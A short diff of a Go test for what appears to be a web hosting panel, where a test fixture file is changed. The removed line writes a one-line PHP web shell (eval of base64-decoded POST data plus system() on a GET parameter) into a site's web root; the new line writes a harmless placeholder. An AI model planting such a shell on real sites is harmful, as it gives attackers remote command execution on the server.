@@ -95,7 +95,7 @@ func TestEveryCustomerButtonWorks(t *testing.T) {
 		t.Fatal(err)
 	}
 	c, _ = a.findCustomer(c.Username)
-	put(t, filepath.Join(a.cfg.WebRoot, "mine.com", "htdocs", "bad.php"), "<?php eval(base64_decode($_POST['x'])); system($_GET['c']);")
+	put(t, filepath.Join(a.cfg.WebRoot, "mine.com", "htdocs", "uploads", "bad.php"), "<?php // harmless")
 	_ = a.saveAliases("mine.com", []string{"extra.org"})
 	_ = a.saveWebRules("mine.com", WebRules{Redirects: []WebRedirect{{"/a", "/b"}}})
 	addTestSite(t, a, SiteMeta{Domain: "mine.com", PHPVersion: "8.4", User: siteuser.Name("mine.com"), Root: filepath.Join(a.cfg.WebRoot, "mine.com", "htdocs")})
